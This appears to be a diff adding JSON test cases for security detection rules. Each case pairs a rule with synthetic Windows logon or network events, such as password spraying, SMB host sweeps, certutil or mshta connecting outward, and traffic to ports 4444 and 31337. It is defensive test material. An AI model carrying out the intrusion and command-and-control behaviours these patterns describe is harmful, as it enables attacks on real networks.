+ "beyond": [
+  {
+   "rule": "rule.failed_logon_burst_from_source",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "203.0.113.7",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 9,
+   "from": {
+    "file": "rules/tests/failed_logon_burst_from_source.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.failed_logon_restricted_account",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 10,
+     "outcome": "failure",
+     "status": "0xc000015b",
+     "sub_status": "0x0",
+     "auth": "Negotiate",
+     "src_ip": "10.0.0.32",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/failed_logon_restricted_account.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.failed_logon_restricted_account",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "logon",
+     "type": 2,
+     "outcome": "failure",
+     "status": "0xc000006e",
+     "sub_status": "0xc0000193",
+     "auth": "Negotiate",
+     "src_ip": "",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/failed_logon_restricted_account.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.failed_logon_restricted_account",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "0xc000006e",
+     "sub_status": "0xc0000072",
+     "auth": "NTLM",
+     "src_ip": "10.0.0.31",
+     "workstation": "WS-TEST-01",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/failed_logon_restricted_account.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.inbound_remote_admin_from_public_ip",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "inbound",
+     "src_ip": "203.0.113.50",
+     "src_port": 51515,
+     "dst_ip": "10.0.0.5",
+     "dst_port": 3389
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/inbound_remote_admin_from_public_ip.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.inbound_remote_admin_from_public_ip",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "inbound",
+     "src_ip": "2001:db8::50",
+     "src_port": 40022,
+     "dst_ip": "2001:db8::5",
+     "dst_port": 22
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/inbound_remote_admin_from_public_ip.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.inbound_remote_admin_from_public_ip",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "inbound",
+     "src_ip": "172.32.0.1",
+     "src_port": 50000,
+     "dst_ip": "10.0.0.5",
+     "dst_port": 445
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/inbound_remote_admin_from_public_ip.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.internal_host_sweep",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.1",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.2",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.3",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.4",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.5",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.6",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.7",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.8",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.9",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.10",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.11",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.12",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.13",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.14",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.15",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.16",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.17",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.18",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.19",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.20",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.21",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.22",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.23",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.24",
+     "dst_port": 445
+    },
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "192.168.1.20",
+     "src_port": 50123,
+     "dst_ip": "10.0.1.25",
+     "dst_port": 445
+    }
+   ],
+   "main": 24,
+   "from": {
+    "file": "rules/tests/internal_host_sweep.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.logon_attempt_on_locked_out_account",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "0xc0000234",
+     "sub_status": "0x0",
+     "auth": "",
+     "src_ip": "10.0.0.31",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/logon_attempt_on_locked_out_account.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.logon_attempt_on_locked_out_account",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "logon",
+     "type": 10,
+     "outcome": "failure",
+     "status": "0xc000006e",
+     "sub_status": "0xc0000234",
+     "auth": "",
+     "src_ip": "",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/logon_attempt_on_locked_out_account.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.logon_attempt_on_locked_out_account",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "logon",
+     "type": 2,
+     "outcome": "failure",
+     "status": "0xC0000234",
+     "sub_status": "0x0",
+     "auth": "",
+     "src_ip": "",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/logon_attempt_on_locked_out_account.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.logon_success_after_failures",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "10.20.0.15",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "10.20.0.15",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "10.20.0.15",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "10.20.0.15",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "10.20.0.15",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "10.20.0.15",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 5,
+   "from": {
+    "file": "rules/tests/logon_success_after_failures.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.lolbin_or_script_host_outbound_public",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\certutil.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.20",
+     "src_port": 50123,
+     "dst_ip": "203.0.113.80",
+     "dst_port": 443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/lolbin_or_script_host_outbound_public.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.lolbin_or_script_host_outbound_public",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\mshta.exe",
+     "direction": "outbound",
+     "src_ip": "fd00::20",
+     "src_port": 50124,
+     "dst_ip": "2001:db8::80",
+     "dst_port": 80
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/lolbin_or_script_host_outbound_public.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.lolbin_or_script_host_outbound_public",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\SysWOW64\\rundll32.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.20",
+     "src_port": 50125,
+     "dst_ip": "172.32.0.1",
+     "dst_port": 8443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/lolbin_or_script_host_outbound_public.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.network_logon_from_public_ip",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "NTLM",
+     "src_ip": "2001:db8::5",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/network_logon_from_public_ip.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.network_logon_from_public_ip",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "logon",
+     "type": 8,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Negotiate",
+     "src_ip": "203.0.113.80",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/network_logon_from_public_ip.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.network_logon_from_public_ip",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "172.32.0.1",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/network_logon_from_public_ip.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.non_network_binary_outbound_public",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\gpupdate.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50311,
+     "dst_ip": "198.51.100.77",
+     "dst_port": 443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/non_network_binary_outbound_public.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.non_network_binary_outbound_public",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\cmd.exe",
+     "direction": "outbound",
+     "src_ip": "fd00::21",
+     "src_port": 50311,
+     "dst_ip": "2001:db8::77",
+     "dst_port": 4444
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/non_network_binary_outbound_public.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.non_network_binary_outbound_public",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\calc.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50311,
+     "dst_ip": "172.32.0.1",
+     "dst_port": 443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/non_network_binary_outbound_public.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.office_outbound_nonweb_port_public",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50211,
+     "dst_ip": "198.51.100.9",
+     "dst_port": 445
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_outbound_nonweb_port_public.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_outbound_nonweb_port_public",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+     "direction": "outbound",
+     "src_ip": "fd00::21",
+     "src_port": 50212,
+     "dst_ip": "2001:db8::9",
+     "dst_port": 8080
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_outbound_nonweb_port_public.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.office_outbound_nonweb_port_public",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\POWERPNT.EXE",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50213,
+     "dst_ip": "172.32.0.1",
+     "dst_port": 25
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_outbound_nonweb_port_public.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.outbound_smb_to_public_ip",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50311,
+     "dst_ip": "198.51.100.30",
+     "dst_port": 445
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/outbound_smb_to_public_ip.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.outbound_smb_to_public_ip",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Users\\alice\\AppData\\Local\\Temp\\smbtool.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50311,
+     "dst_ip": "172.32.0.1",
+     "dst_port": 139
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/outbound_smb_to_public_ip.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.outbound_to_c2_typical_port",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Program Files\\Python312\\python.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.22",
+     "src_port": 50312,
+     "dst_ip": "203.0.113.66",
+     "dst_port": 4444
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/outbound_to_c2_typical_port.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.outbound_to_c2_typical_port",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "fd00::22",
+     "src_port": 50313,
+     "dst_ip": "2001:db8::66",
+     "dst_port": 9001
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/outbound_to_c2_typical_port.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.outbound_to_c2_typical_port",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "network",
+     "process": null,
+     "direction": "outbound",
+     "src_ip": "10.0.0.22",
+     "src_port": 50314,
+     "dst_ip": "172.32.0.1",
+     "dst_port": 31337
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/outbound_to_c2_typical_port.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.password_spray_from_source",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "198.51.100.40",
+     "workstation": "",
+     "account": "alice",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "198.51.100.40",
+     "workstation": "",
+     "account": "bob",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "198.51.100.40",
+     "workstation": "",
+     "account": "carol",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "198.51.100.40",
+     "workstation": "",
+     "account": "dave",
+     "domain": "OFICINA"
+    },
+    {
+     "class": "logon",
+     "type": 3,
+     "outcome": "failure",
+     "status": "",
+     "sub_status": "0xc000006a",
+     "auth": "",
+     "src_ip": "198.51.100.40",
+     "workstation": "",
+     "account": "erin",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 4,
+   "from": {
+    "file": "rules/tests/password_spray_from_source.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.powershell_outbound_nonweb_port_public",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50311,
+     "dst_ip": "203.0.113.50",
+     "dst_port": 8081
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_outbound_nonweb_port_public.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.powershell_outbound_nonweb_port_public",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+     "direction": "outbound",
+     "src_ip": "fd00::21",
+     "src_port": 50311,
+     "dst_ip": "2001:db8::50",
+     "dst_port": 4443
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_outbound_nonweb_port_public.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.powershell_outbound_nonweb_port_public",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "network",
+     "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "direction": "outbound",
+     "src_ip": "10.0.0.21",
+     "src_port": 50311,
+     "dst_ip": "172.32.0.1",
+     "dst_port": 22
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_outbound_nonweb_port_public.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.rdp_logon_from_public_ip",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 10,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Negotiate",
+     "src_ip": "198.51.100.23",
+     "workstation": "LAPTOP-7",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/rdp_logon_from_public_ip.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.rdp_logon_from_public_ip",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "logon",
+     "type": 10,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Negotiate",
+     "src_ip": "2001:db8::23",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/rdp_logon_from_public_ip.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.rdp_logon_from_public_ip",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "logon",
+     "type": 10,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "",
+     "src_ip": "172.32.0.1",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/rdp_logon_from_public_ip.test.json",
+    "place": 3
+   }
+  }
+ ]
+}
